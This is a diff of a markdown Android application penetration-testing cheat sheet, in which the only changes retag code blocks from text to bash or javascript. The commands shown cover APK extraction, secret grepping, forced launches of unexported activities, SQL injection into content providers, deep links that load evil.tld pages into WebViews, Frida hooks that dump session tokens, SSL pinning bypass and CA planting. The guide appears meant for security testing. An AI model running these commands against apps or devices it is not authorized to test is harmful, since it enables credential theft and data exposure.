@@ -41,13 +41,13 @@ Android application security examines how an APK exposes data and functionality 
 <summary>APK Acquisition &amp; Unpacking</summary>
 
 {% code title="Modern apps ship as App Bundles, so expect base.apk plus split_config.*.apk" overflow="wrap" %}
-```text
+```bash
 adb shell pm path com.target.app
 ```
 {% endcode %}
 
 {% code title="Use the exact path printed by &#x27;pm path&#x27;; the hashed dir name changes per install" overflow="wrap" %}
-```text
+```bash
 adb pull /data/app/~~xQ../com.target.app-1/base.apk ./base.apk
 ```
 {% endcode %}
@@ -71,7 +71,7 @@ jadx -d jadx-out/ base.apk   # or: jadx-gui base.apk
 {% endcode %}
 
 {% code title="Native code often hides crypto/keys; flutter apps put logic in libapp.so" overflow="wrap" %}
-```text
+```bash
 unzip -o base.apk -d unzipped/ && ls unzipped/lib/
 ```
 {% endcode %}
@@ -89,19 +89,19 @@ d2j-dex2jar.sh classes.dex -o app.jar
 <summary>Static Analysis — Manifest &amp; Secrets</summary>
 
 {% code title="On API 31+ any component with an intent-filter must set exported explicitly — review every one" overflow="wrap" %}
-```text
+```bash
 grep -nE 'android:exported="true"' out/AndroidManifest.xml
 ```
 {% endcode %}
 
 {% code title="debuggable lets run-as read app data; allowBackup lets &#x27;adb backup&#x27; exfiltrate it" overflow="wrap" %}
-```text
+```bash
 grep -nE 'android:debuggable="true"|usesCleartextTraffic="true"|allowBackup="true"' out/AndroidManifest.xml
 ```
 {% endcode %}
 
 {% code title="AIza... = Google API key; check strings.xml, BuildConfig, and assets/" overflow="wrap" %}
-```text
+```bash
 grep -rniE 'api[_-]?key|secret|password|token|bearer|aws_|AIza' jadx-out/ unzipped/res/
 ```
 {% endcode %}
@@ -113,13 +113,13 @@ apkleaks -f base.apk
 {% endcode %}
 
 {% code title="Tells you which domains are pinned and whether user CAs are trusted" overflow="wrap" %}
-```text
+```bash
 grep -rn 'network_security_config' out/AndroidManifest.xml && cat out/res/xml/network_security_config.xml
 ```
 {% endcode %}
 
 {% code title="Misconfigured Firebase rules are a classic mobile-to-backend data exposure" overflow="wrap" %}
-```text
+```bash
 grep -rniE 'firebaseio\.com|firebasedatabase\.app' jadx-out/ unzipped/
 ```
 {% endcode %}
@@ -137,43 +137,43 @@ semgrep --config p/mobsfscan jadx-out/   # or run mobsf on the APK
 <summary>ADB &amp; Component / Intent Abuse</summary>
 
 {% code title="Classic broken-access-control: reach internal screens without logging in" overflow="wrap" %}
-```text
+```bash
 adb shell am start -n com.target.app/.AdminActivity
 ```
 {% endcode %}
 
 {% code title="If the activity loads the extra into a WebView you may get XSS/exfil or token theft" overflow="wrap" %}
-```text
+```bash
 adb shell am start -n com.target.app/.WebActivity --es url 'https://evil.tld'
 ```
 {% endcode %}
 
 {% code title="Receivers that act on untrusted broadcasts enable privilege/state manipulation" overflow="wrap" %}
-```text
+```bash
 adb shell am broadcast -a com.target.app.ACTION_SYNC --es token AAA
 ```
 {% endcode %}
 
 {% code title="Try sub-paths and append &#x27;/../&#x27; for path-traversal into other provider tables" overflow="wrap" %}
-```text
+```bash
 adb shell content query --uri content://com.target.app.provider/users
 ```
 {% endcode %}
 
 {% code title="Providers backed by SQLiteDatabase.query() are frequently injectable" overflow="wrap" %}
-```text
+```bash
 adb shell content query --uri content://com.target.app.provider/users --where "id='1' OR '1'='1'"
 ```
 {% endcode %}
 
 {% code title="drozer&#x27;s app.provider.* modules automate provider read/inject/traversal testing" overflow="wrap" %}
-```text
+```bash
 drozer console connect  then: run app.activity.info -a com.target.app
 ```
 {% endcode %}
 
 {% code title="Often stores session tokens, PINs, and &#x27;remember me&#x27; creds in plaintext" overflow="wrap" %}
-```text
+```bash
 adb shell run-as com.target.app cat /data/data/com.target.app/shared_prefs/*.xml
 ```
 {% endcode %}
@@ -185,31 +185,31 @@ adb shell run-as com.target.app cat /data/data/com.target.app/shared_prefs/*.xml
 <summary>Deep Links &amp; App Links</summary>
 
 {% code title="Maps the deep-link attack surface — every scheme/host is a remote entry point" overflow="wrap" %}
-```text
+```bash
 adb shell dumpsys package com.target.app | grep -A3 -iE 'Schemes|Authorities|android.intent.action.VIEW'
 ```
 {% endcode %}
 
 {% code title="Test for auth bypass, open-redirect-to-WebView, and unvalidated token handling" overflow="wrap" %}
-```text
+```bash
 adb shell am start -W -a android.intent.action.VIEW -d 'targetapp://reset?token=ATTACKER'
 ```
 {% endcode %}
 
 {% code title="App Links are autoVerify https; weak param validation = business-logic abuse" overflow="wrap" %}
-```text
+```bash
 adb shell am start -a android.intent.action.VIEW -d 'https://target.com/pay?amount=1'
 ```
 {% endcode %}
 
 {% code title="Missing/misconfigured assetlinks.json lets a malicious app hijack the https links" overflow="wrap" %}
-```text
+```bash
 curl -s https://target.com/.well-known/assetlinks.json | jq .
 ```
 {% endcode %}
 
 {% code title="If addJavascriptInterface is exposed, arbitrary URL load can reach native methods" overflow="wrap" %}
-```text
+```bash
 adb shell am start -a android.intent.action.VIEW -d 'targetapp://webview?url=https://evil.tld/x.html'
 ```
 {% endcode %}
@@ -233,31 +233,31 @@ frida-ps -Uai   # list installed/running apps on the USB device
 {% endcode %}
 
 {% code title="-f spawns (early hook); use &#x27;-U -n com.target.app&#x27; to attach to a running process" overflow="wrap" %}
-```text
+```bash
 frida -U -f com.target.app -l hook.js --no-pause
 ```
 {% endcode %}
 
 {% code title="Core pattern — overload-aware hooking reveals plaintext before encryption" overflow="wrap" %}
-```text
+```javascript
 Java.perform(function(){ var c=Java.use('com.target.app.Crypto'); c.encrypt.implementation=function(s){ console.log('[+] enc input:',s); return this.encrypt(s); }; });
 ```
 {% endcode %}
 
 {% code title="Great for ripping session tokens/keys out of objects already in memory" overflow="wrap" %}
-```text
+```javascript
 Java.choose('com.target.app.Session', { onMatch:function(o){ console.log('token=', o.token.value); }, onComplete:function(){} });
 ```
 {% endcode %}
 
 {% code title="objection&#x27;s &#x27;android root disable&#x27; covers common RootBeer / build-prop checks" overflow="wrap" %}
-```text
+```bash
 frida -U -n com.target.app --runtime=v8 -l rootbypass.js
 ```
 {% endcode %}
 
 {% code title="objection wraps Frida — fast for enumerating which methods touch sensitive data" overflow="wrap" %}
-```text
+```bash
 objection -g com.target.app explore  then: android hooking watch class com.target.app.Login
 ```
 {% endcode %}
@@ -275,13 +275,13 @@ android keystore list   (inside objection)
 <summary>SSL/TLS Pinning Bypass</summary>
 
 {% code title="First thing to try — covers the vast majority of OkHttp/Java pinning" overflow="wrap" %}
-```text
+```bash
 frida -U -f com.target.app -l frida-multiple-unpinning.js --no-pause
 ```
 {% endcode %}
 
 {% code title="Quick win when you don&#x27;t want to manage a standalone script" overflow="wrap" %}
-```text
+```bash
 objection -g com.target.app explore  then: android sslpinning disable
 ```
 {% endcode %}
@@ -293,19 +293,19 @@ objection -g com.target.app explore  then: android sslpinning disable
 {% endcode %}
 
 {% code title="Needed since API 24, apps don&#x27;t trust user CAs unless configured; remount /system rw first" overflow="wrap" %}
-```text
+```bash
 openssl x509 -inform DER -in burp.der -out burp.pem  && hash=$(openssl x509 -inform PEM -subject_hash_old -in burp.pem | head -1) && adb push burp.pem /system/etc/security/cacerts/$hash.0
 ```
 {% endcode %}
 
 {% code title="Use when an app wraps OkHttp oddly or strips it — hook the exact overload" overflow="wrap" %}
-```text
+```javascript
 Java.use('okhttp3.CertificatePinner').check.overload('java.lang.String','java.util.List').implementation=function(){ return; };
 ```
 {% endcode %}
 
 {% code title="Pinning bypass is pointless until intercepting; clear with &#x27;http_proxy :0&#x27; after" overflow="wrap" %}
-```text
+```bash
 adb shell settings put global http_proxy 192.168.1.50:8080   (or use Wi-Fi proxy / adb reverse tcp:8080 tcp:8080)
 ```
 {% endcode %}
@@ -317,13 +317,13 @@ adb shell settings put global http_proxy 192.168.1.50:8080   (or use Wi-Fi proxy
 <summary>Local Storage, Keystore &amp; Crypto</summary>
 
 {% code title="SQLCipher-encrypted DBs need the key — hook the open() call with Frida to recover it" overflow="wrap" %}
-```text
+```bash
 adb shell run-as com.target.app sqlite3 databases/app.db '.tables' '.dump'
 ```
 {% endcode %}
 
 {% code title="Pre-API-31 vector; demonstrates data-at-rest exposure without root" overflow="wrap" %}
-```text
+```bash
 adb backup -f data.ab com.target.app && dd if=data.ab bs=1 skip=24 | zlib-flate -uncompress | tar xvf -
 ```
 {% endcode %}
@@ -347,7 +347,7 @@ keytool -list -printcert -jarfile base.apk   (or: apksigner verify --print-certs
 {% endcode %}
 
 {% code title="External storage is readable by other apps/users — sensitive files there leak" overflow="wrap" %}
-```text
+```bash
 grep -rniE 'MODE_WORLD_READABLE|MODE_WORLD_WRITEABLE|getExternalFilesDir|getExternalStorage' jadx-out/
 ```
 {% endcode %}
